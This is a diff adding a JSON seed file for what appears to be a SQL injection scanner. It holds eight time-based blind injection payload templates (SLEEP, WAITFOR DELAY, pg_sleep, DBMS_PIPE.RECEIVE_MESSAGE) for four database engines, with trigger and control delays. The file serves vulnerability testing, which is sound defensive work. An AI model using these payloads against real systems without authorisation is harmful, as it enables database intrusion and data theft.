@@ -1,0 +1,15 @@
+{
+  "technique": "time",
+  "schemaVersion": "sqli-seed-v1",
+  "note": "Delay templates parameterised by {{delaySeconds}}; the trigger uses trueDelaySeconds, the control uses falseDelaySeconds. Judged by TimeBasedOracle. Ported from the old (NUMERIC|STRING)_TIME_BASED.",
+  "seeds": [
+    { "id": "time-string-mysql", "context": "string", "dbms": "mysql", "template": "' AND SLEEP({{delaySeconds}})-- -", "trueDelaySeconds": 4, "falseDelaySeconds": 0 },
+    { "id": "time-string-mssql", "context": "string", "dbms": "mssql", "template": "'; WAITFOR DELAY '0:0:{{delaySeconds}}'-- -", "trueDelaySeconds": 4, "falseDelaySeconds": 0 },
+    { "id": "time-string-postgresql", "context": "string", "dbms": "postgresql", "template": "'; SELECT pg_sleep({{delaySeconds}})-- -", "trueDelaySeconds": 4, "falseDelaySeconds": 0 },
+    { "id": "time-string-oracle", "context": "string", "dbms": "oracle", "template": "' AND DBMS_PIPE.RECEIVE_MESSAGE('A',{{delaySeconds}})=0", "trueDelaySeconds": 4, "falseDelaySeconds": 0 },
+    { "id": "time-numeric-mysql", "context": "numeric", "dbms": "mysql", "template": "1 AND SLEEP({{delaySeconds}})", "trueDelaySeconds": 4, "falseDelaySeconds": 0 },
+    { "id": "time-numeric-mssql", "context": "numeric", "dbms": "mssql", "template": "1; WAITFOR DELAY '0:0:{{delaySeconds}}'-- -", "trueDelaySeconds": 4, "falseDelaySeconds": 0 },
+    { "id": "time-numeric-postgresql", "context": "numeric", "dbms": "postgresql", "template": "1; SELECT pg_sleep({{delaySeconds}})-- -", "trueDelaySeconds": 4, "falseDelaySeconds": 0 },
+    { "id": "time-numeric-oracle", "context": "numeric", "dbms": "oracle", "template": "1 AND DBMS_PIPE.RECEIVE_MESSAGE('A',{{delaySeconds}})=0", "trueDelaySeconds": 4, "falseDelaySeconds": 0 }
+  ]
+}
